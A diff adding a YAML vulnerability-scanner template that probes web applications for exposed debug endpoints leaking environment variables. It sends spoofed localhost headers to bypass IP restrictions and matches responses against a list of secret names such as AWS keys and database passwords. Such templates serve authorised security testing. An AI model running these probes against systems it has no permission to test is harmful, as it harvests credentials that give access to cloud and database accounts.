@@ -1,0 +1,124 @@
+id: custom-debug-env-leak
+
+info:
+  name: Debug Parameter Environment Variables Leak
+  author: private_hunter
+  severity: high
+  description: |
+    Обнаружение оставшегося дебаг-режима, приводящего к утечке переменных окружения
+    (AWS keys, DB credentials, secret tokens) через параметр ?debug=true или похожие.
+  reference:
+    - https://owasp.org/www-community/attacks/Information_exposure
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 7.5
+    cwe-id: CWE-200
+  tags: exposure,debug,config,env,apikey,keys
+  metadata:
+    max-request: 26
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/?debug=true"
+      - "{{BaseURL}}/?debug=1"
+      - "{{BaseURL}}/?debug=yes"
+      - "{{BaseURL}}/?DEBUG=true"
+      - "{{BaseURL}}/?debug_mode=true"
+      - "{{BaseURL}}/?__debug=true"
+      - "{{BaseURL}}/api?debug=true"
+      - "{{BaseURL}}/api/v1?debug=true"
+      - "{{BaseURL}}/debug"
+      - "{{BaseURL}}/_debug"
+      - "{{BaseURL}}/api/debug"
+      - "{{BaseURL}}/actuator/env"
+
+    headers:
+      User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36"
+      X-Forwarded-For: "127.0.0.1"
+      X-Originating-IP: "127.0.0.1"
+      X-Remote-IP: "127.0.0.1"
+      X-Remote-Addr: "127.0.0.1"
+      X-Forwarded-Host: "localhost"
+      X-Client-IP: "127.0.0.1"
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        part: all
+        words:
+          - "application/json"
+          - "\"environment\""
+          - "\"env\""
+          - "\"config\""
+          - "\"variables\""
+        condition: or
+
+      - type: word
+        part: body
+        words:
+          - "AWS_SECRET_ACCESS_KEY"
+          - "AWS_ACCESS_KEY_ID"
+          - "DB_PASSWORD"
+          - "DB_USER"
+          - "DATABASE_URL"
+          - "SECRET_KEY"
+          - "API_KEY"
+          - "API_SECRET"
+          - "PRIVATE_KEY"
+          - "JWT_SECRET"
+          - "SMTP_PASSWORD"
+          - "REDIS_URL"
+          - "MONGO_URL"
+          - "STRIPE_SECRET"
+          - "SENDGRID_API_KEY"
+        condition: or
+
+      - type: dsl
+        dsl:
+          - "len(body) > 100"
+
+      - type: word
+        part: body
+        words:
+          - "\"openapi\":"
+          - "\"swagger\":"
+          - "swagger-ui"
+        negative: true
+
+  - method: POST
+    path:
+      - "{{BaseURL}}/?debug=true"
+      - "{{BaseURL}}/api/v1?debug=true"
+
+    headers:
+      User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36"
+      Content-Type: "application/json"
+      X-Forwarded-For: "127.0.0.1"
+      X-Originating-IP: "127.0.0.1"
+
+    body: '{"debug":true,"verbose":true}'
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        part: body
+        words:
+          - "AWS_SECRET_ACCESS_KEY"
+          - "DB_PASSWORD"
+          - "DATABASE_URL"
+          - "SECRET_KEY"
+          - "PRIVATE_KEY"
+        condition: or
+
+      - type: dsl
+        dsl:
+          - "len(body) > 100"
